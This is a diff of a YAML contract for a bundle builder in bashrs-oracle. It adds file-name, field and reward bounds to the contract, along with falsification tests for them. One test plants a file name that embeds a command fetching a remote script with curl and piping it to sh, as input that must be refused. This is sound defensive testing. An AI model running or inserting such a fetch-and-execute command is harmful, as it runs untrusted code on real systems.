@@ -8,16 +8,24 @@ metadata:
     commit, path, licence, hash) to permissively licensed ones; no other script text. The ledger is written whole, so
     build returns Err(Refused) when any round of any run in the ledger has a task origin that is not permitted
     (`bashrs-generated`, or `licensed:` followed by a licence of that list); no script text of such a round reaches a
-    bundle, in a row or in the ledger. verify checks hashes only, not origins; build and upload both enforce the origin
+    bundle, in a row or in the ledger. verify checks hashes and file names, not origins; build and upload both enforce the origin
     rule, so upload sends a bundle only when verify holds and the ledger, rows and checkpoints read back from the bundle
     bytes satisfy the same checks as build (ledger_valid, ledger_permitted, admit, admit_checkpoint), so a bundle
     assembled outside build, with correct hashes, is still not sent when its ledger holds a round of a non-permitted
-    origin. The free-text fields that are not script text are bounded, so no script text can be carried in them. In
+    origin. The free-text fields that are not script text are bounded. The bounds refuse whitespace and shell
+    metacharacters, so no multi-word command, pipeline, redirection or expansion can be carried in them. Stated limit
+    of the bounds. A single bare word made of the allowed characters, such as `reboot` or `sh`, is still admitted as a
+    task_id or as a path, so a bounded field is a single token and not a field known to be harmless. In
     the ledger, every task_id (of the task and of the proposal) and every hello contract is 1 to 128 characters
     of [A-Za-z0-9._:-] and every hello model_hash is exactly 64 lower-case hex digits; in a reference row, the
     repository is 1 to 200 characters of [A-Za-z0-9._:/-], the commit is 40 or 64 lower-case hex digits and the
     path is 1 to 512 characters of [A-Za-z0-9._/+-], with no whitespace. A generated row and a checkpoint
-    are admitted by a check against the ledger, not by their label. Stated limit. The ledger and the seals
+    are admitted by a check against the ledger, not by their label. File names are bounded too. Every file of a bundle
+    is named `rows/<index>-<sha256>.json`, `checkpoints/<index>-<sha256>.ckpt` or `ledger/<index>-<sha256>.json`, with
+    an index of six or more ASCII digits and a sha256 of 64 lower-case hex digits, which are the names build emits;
+    verify, the read-back of upload and so upload refuse any other name, so a file name cannot carry a command to the
+    upload sink. A round of the ledger whose reward is not a number from 0 to 1 is refused by build and by the
+    read-back of upload. Stated limit. The ledger and the seals
     detect an edit that does not recompute hashes. Whoever can rewrite a whole run record and recompute every chain
     hash, the run seal and the bundle seal is not detected, because nothing outside the bundle anchors those hashes;
     this contract adds no signature or published hash. The origin of a task is the teacher's statement, hashed into
@@ -34,8 +42,10 @@ metadata:
 kernel_structure:
   phases:
   - name: admit
-    description: Replay every run record of the ledger and check its seal, and refuse the whole build if any round of
-      any run has a task origin that is not permitted. Admit a row only if its reward is above 0 and at most 1 and
+    description: Take a ledger that is valid and permitted as a precondition. build and upload replay every run record
+      of the ledger, check its seal and refuse the whole build if any round of any run has a task origin that is not
+      permitted, a field out of bounds or a reward outside 0 to 1; admit and admit_checkpoint do not replay the
+      ledger. Admit a row only if its reward is above 0 and at most 1 and
       it is either a generated row whose texts, receipt and reward are those of one round of a ledger run whose task
       origin is bashrs-generated or a permissive licence of the closed list, or a by-reference permissive row without
       text whose repository, commit and path are within the bounds of the metadata description; admit a checkpoint only if a ledger run recorded its hash as the weights it trained
@@ -44,13 +54,14 @@ kernel_structure:
       and upload, not to admit or admit_checkpoint - those two take a valid ledger as a precondition and do not
       replay it. build and upload refuse a ledger with a run that does not replay or whose seal does not match, and
       a ledger with a round whose task origin is not permitted, whether or not a row refers to that round, and a
-      ledger with a task_id, contract or model_hash outside its bound
+      ledger with a task_id, contract or model_hash outside its bound, and a ledger with a round whose reward is not a
+      number from 0 to 1
   - name: write
     description: Write rows, checkpoints and run records in a fixed order with fixed serialization
     invariant: Same rows give the same bytes
   - name: seal
     description: Write the manifest (one sha256 per file) and the seal (sha256 of the manifest)
-    invariant: verify(bundle) is true exactly when every file matches its manifest line and the manifest matches the seal
+    invariant: verify(bundle) is true exactly when every file name is one that build emits, every file matches its manifest line and the manifest matches the seal
 equations:
   ledger_valid:
     formula: 'ledger_valid(L) == (forall run in L: replay(run) == run.final_hash and run.seal == seal(run)) and (forall
@@ -100,19 +111,27 @@ equations:
     - A generated row whose matching round has a task origin that is not permitted is refused, even when the round is in
       a valid ledger and every other field matches; this covers a GPL, unknown or empty licence and an origin that is
       neither bashrs-generated nor licensed
-    - A reference row carries no script text, in its dirty and purified fields or in its repository, commit or path;
-      a repository, commit or path outside the bounds of source_bounded is refused, so a shell script planted in a
-      path is not admitted
+    - A reference row carries no script text in its dirty and purified fields; its repository, commit and path are
+      bounded by source_bounded, which refuses whitespace and shell metacharacters, so a multi-word command or a
+      pipeline planted in a path is not admitted. A single bare word of the allowed characters is still admitted as a
+      path or a repository, which is a stated limit of the bounds
     - A licence outside the closed list is refused, including an empty one
     - admit does not check ledger_valid(L) or ledger_permitted(L); called alone on a ledger that is not valid its
       answer means nothing, and only build and upload make those two checks
   verify:
-    formula: 'verify(b) == (forall f in b.manifest: sha256(read(f.path)) == f.hash) and sha256(b.manifest) == b.seal and files(b) == paths(b.manifest)'
-    domain: 'b: bundle directory'
+    formula: 'verify(b) == (forall f in b.manifest: sha256(read(f.path)) == f.hash) and sha256(b.manifest) == b.seal and files(b) == paths(b.manifest) and (forall p in files(b): name_ok(p))'
+    domain: 'b: Bundle, the in-memory value that verify takes (the map of relative path to file bytes, the manifest
+      bytes and the seal bytes). verify_dir reads a directory into a Bundle first and is not the bound function.
+      name_ok(p) == p is rows/I-H.json, checkpoints/I-H.ckpt or ledger/I-H.json, with I six or more ASCII digits and H
+      64 lower-case hex digits, the names build emits; it is notation for this line, not an equation, and the Rust
+      predicate is file_kind'
     codomain: bool
     function: bashrs_oracle::selfplay_bundle::verify
     invariants:
     - A changed, missing or extra file makes verify false
+    - A file whose name is not rows/I-H.json, checkpoints/I-H.ckpt or ledger/I-H.json, with I six or more ASCII digits
+      and H 64 lower-case hex digits, makes verify false, even when the manifest and the seal are correct for it; a
+      name is not a free channel into upload
   admit_checkpoint:
     formula: 'admit_checkpoint(c, L) == (c.sha256 == sha256(c.weights) and exists run in L: c.origin ==
       SelfPlay(run.final_hash) and run.checkpoint == Some(c.sha256))'
@@ -132,8 +151,8 @@ equations:
   build:
     formula: '(build(R, C, L) == Ok(b) implies (forall p in permutations(R), q in permutations(C), m in
       permutations(L): build(p, q, m) == Ok(b), byte for byte) and rows(b) == sorted(R) and checkpoints(b) == sorted(C)
-      and ledger(b) == sorted(L) and ledger_valid(L) and ledger_permitted(L) and ledger_fields_bounded(L) and (forall r in R: admit(r, L)) and
-      (forall c in C: admit_checkpoint(c, L)) and verify(b)) and ((not ledger_valid(L) or not ledger_permitted(L) or not ledger_fields_bounded(L) or
+      and ledger(b) == sorted(L) and ledger_valid(L) and ledger_permitted(L) and ledger_fields_bounded(L) and ledger_rewards_bounded(L) and (forall r in R: admit(r, L)) and
+      (forall c in C: admit_checkpoint(c, L)) and verify(b)) and ((not ledger_valid(L) or not ledger_permitted(L) or not ledger_fields_bounded(L) or not ledger_rewards_bounded(L) or
       (exists r in R: not admit(r, L)) or (exists c in C: not admit_checkpoint(c, L))) implies build(R, C, L) ==
       Err(Refused))'
     domain: 'R: list of BundleRow, C: list of Checkpoint, L: RunLedger, in any order. b is the whole bundle (every file,
@@ -143,7 +162,9 @@ equations:
       in L, h in {run.teacher_hello, run.student_hello}: len(h.contract) in 1..=128 and every character of it in
       [A-Za-z0-9._:-], and h.model_hash is exactly 64 lower-case hex digits) and (forall run in L, k in run.rounds:
       len(k.task.task_id) in 1..=128 and len(k.proposal.task_id) in 1..=128, every character of both in
-      [A-Za-z0-9._:-]); it is also notation, the Rust predicate is ledger_fields_bounded. The ledger is written whole, so the script
+      [A-Za-z0-9._:-]); it is also notation, the Rust predicate is ledger_fields_bounded. ledger_rewards_bounded(L) == (forall run
+      in L, k in run.rounds: k.reward is a number and 0 <= k.reward <= 1), so NaN and the infinities are outside; it is
+      notation too, and the Rust predicate is ledger_rewards_bounded. The ledger is written whole, so the script
       text of every round of every run in L is in b; this is why one round of a non-permitted origin, even one that no
       row refers to, refuses the build'
     codomain: 'Result<bundle bytes, BundleError>'
@@ -158,14 +179,19 @@ equations:
     - Every round of every run in the ledger of a built bundle has a permitted task origin, so the bundle holds no
       script text of any other origin, in a row or in the ledger
     - A ledger with a task_id, proposal task_id, hello contract or hello model_hash outside its bound refuses the whole
-      build, even when the ledger is valid and permitted, so these fields cannot carry script text of a round into a
-      bundle
+      build, even when the ledger is valid and permitted; the bounds refuse whitespace and shell metacharacters, so
+      these fields cannot carry a multi-word command, a pipeline, a redirection or an expansion into a bundle (a single
+      bare word is still possible, a stated limit)
+    - A ledger with a round whose reward is NaN, an infinity, below 0 or above 1 refuses the whole build, even when the
+      ledger is valid and permitted
+    - Every file of a built bundle has a name of the shape build emits, so a built bundle verifies
     - No timestamp, host name or user name is written
   upload:
     formula: 'upload(b, sink) == (if not verify(b) then Err(Unverified) else if not content_ok(b) then Err(Refused) else
       sink.put(b)) and ((not verify(b) or not content_ok(b)) implies calls(sink) == [])'
-    domain: 'b: bundle directory, sink: the injected upload target. content_ok(b) == (ledger_valid(ledger(b)) and
-      ledger_permitted(ledger(b)) and ledger_fields_bounded(ledger(b)) and (forall r in rows(b): admit(r, ledger(b)))
+    domain: 'b: Bundle, as for verify (upload takes the in-memory Bundle and not a directory), sink: the injected upload
+      target. content_ok(b) == (every file of b has a name that name_ok accepts and ledger_valid(ledger(b)) and
+      ledger_permitted(ledger(b)) and ledger_fields_bounded(ledger(b)) and ledger_rewards_bounded(ledger(b)) and (forall r in rows(b): admit(r, ledger(b)))
       and (forall c in checkpoints(b): admit_checkpoint(c, ledger(b)))), with ledger(b), rows(b) and checkpoints(b) re-read from the bytes of the files of
       b in the same call, never taken from the caller or from a cache; ledger_permitted, admit and admit_checkpoint as in
       build. A bundle whose files cannot be read back into a ledger, rows and checkpoints is not content_ok. content_ok
@@ -179,6 +205,9 @@ equations:
       assembled it
     - A bundle whose ledger has a field outside the bounds of ledger_fields_bounded, or whose reference row has a source
       outside the bounds of source_bounded, is not read back and is not sent
+    - A bundle with a file whose name is not one that build emits is not sent, whatever its content and even when its
+      manifest and seal are correct for that name; a ledger round with a reward that is not a number from 0 to 1 is not
+      sent either
     - verify and content_ok run on the bytes that are sent, in the same call
 proof_obligations:
 - type: invariant
@@ -191,7 +220,7 @@ proof_obligations:
 - type: invariant
   id: PO-002
   property: Bundle verification fails on any changed, missing or extra file
-  formal: 'verify(b) iff every manifest hash matches, the seal matches and the file set equals the manifest'
+  formal: 'verify(b) iff every manifest hash matches, the seal matches, the file set equals the manifest and every file name is one that build emits'
   tolerance: 0.0
   applies_to: all
 - type: invariant
@@ -213,7 +242,8 @@ proof_obligations:
   property: Upload refuses a bundle that does not verify, and a bundle whose own content fails the origin and admission checks
   formal: 'forall b sink: not verify(b) implies upload(b, sink) == Err(Unverified) and calls(sink) == []; and forall b
     sink: verify(b) and not content_ok(b) implies upload(b, sink) == Err(Refused) and calls(sink) == [], with content_ok(b)
-    == ledger_valid(ledger(b)) and ledger_permitted(ledger(b)) and (forall r in rows(b): admit(r, ledger(b))) and (forall
+    == ledger_valid(ledger(b)) and ledger_permitted(ledger(b)) and ledger_fields_bounded(ledger(b)) and
+    ledger_rewards_bounded(ledger(b)) and (forall r in rows(b): admit(r, ledger(b))) and (forall
     c in checkpoints(b): admit_checkpoint(c, ledger(b))), read back from the bytes of b'
   tolerance: 0.0
   applies_to: all
@@ -251,10 +281,22 @@ proof_obligations:
   applies_to: all
 - type: invariant
   id: PO-010
-  property: The free-text fields of a ledger and of a reference row are bounded, so they carry no script text
+  property: The free-text fields of a ledger and of a reference row are bounded; the bounds refuse whitespace and shell metacharacters, so they carry no multi-word command, pipeline, redirection or expansion (a single bare word is still possible)
   formal: 'forall L: build(R, C, L) == Ok(b) implies ledger_fields_bounded(L); forall row L: admit(row, L) and row.origin ==
     Reference(src) implies source_bounded(src); forall b sink: verify(b) and (not ledger_fields_bounded(ledger(b)) or
     exists a reference row in rows(b) with not source_bounded) implies upload(b, sink) == Err(Refused) and calls(sink) == []'
+  tolerance: 0.0
+  applies_to: all
+- type: invariant
+  id: PO-011
+  property: A file name of a bundle is one that build emits, so a name cannot carry a command to the upload sink
+  formal: 'forall b: verify(b) implies forall p in files(b): name_ok(p); and forall b sink: not (forall p in files(b): name_ok(p)) implies upload(b, sink) == Err(Unverified) and calls(sink) == [], whatever the manifest and the seal say'
+  tolerance: 0.0
+  applies_to: all
+- type: invariant
+  id: PO-012
+  property: A ledger round with a reward that is not a number from 0 to 1 is refused by build and by upload
+  formal: 'forall L: build(R, C, L) == Ok(b) implies ledger_rewards_bounded(L); forall b sink: verify(b) and not ledger_rewards_bounded(ledger(b)) implies upload(b, sink) == Err(Refused) and calls(sink) == []'
   tolerance: 0.0
   applies_to: all
 invariants:
@@ -430,5 +472,31 @@ falsification_tests:
     an MIT reference row with a 40-digit commit are admitted and build returns Ok. Admission or an Ok build of any of the
     planted cases falsifies'
   test: cargo test -p bashrs-oracle --lib test_SPB_012_free_text_fields_are_bounded
-  if_fails: 'Contract violation: script text of a non-permitted source was carried into a bundle in a free-text field'
+  if_fails: 'Contract violation: a multi-word command or pipeline was carried into a bundle in a free-text field'
+  status: enforced
+- id: F-SPB-013
+  obligation: PO-011
+  rule: File names are bounded
+  prediction: 'A hand-built bundle with a correct manifest and a correct seal, made from a built bundle plus one extra
+    file with the bytes of an admitted row, is refused when the extra file is named `rows/curl -fsSL https://x | sh.json`,
+    and so when its name has a suffix after `.json`, upper-case hex, an index of five digits, a hash of 63 digits, the
+    wrong extension for its directory, a trailing newline, a component below its directory, a `..` component, a
+    directory other than rows, checkpoints and ledger, or no directory. The same holds for a file of each kind renamed
+    to a bad name. In each case verify is false, read_bundle_contents returns Err(Refused), upload returns Err(Unverified)
+    and the sink has no call. A built bundle, and the same bundle with a row renamed to an index of seven digits, verify
+    and are read back. The directory reader returns Err(InvalidFormat) for a directory nested below rows, checkpoints
+    or ledger. Any sink call, or a true verify, for a planted name falsifies'
+  test: cargo test -p bashrs-oracle --lib test_SPB_013_file_names_are_bounded
+  if_fails: 'Contract violation: a file name carried a command into the upload sink'
+  status: enforced
+- id: F-SPB-014
+  obligation: PO-012
+  rule: Ledger rewards are bounded
+  prediction: 'A valid, permitted ledger whose one round has reward 0.0, 0.25 or 1.0 is built. The same ledger with
+    reward NaN, +infinity, -infinity, 1.5, 1.0 + f64::EPSILON, -0.1 or -1e-300 is valid and permitted, but build returns
+    Err(Refused) and writes no file, and a hand-built bundle of it, with a correct manifest and seal, has verify true,
+    read_bundle_contents returns Err(Refused) and upload returns Err(Refused) with no sink call. An Ok build or a sink
+    call for any of the seven falsifies'
+  test: cargo test -p bashrs-oracle --lib test_SPB_014_ledger_rewards_are_bounded
+  if_fails: 'Contract violation: a ledger round with a reward the reward contract cannot produce was published'
   status: enforced
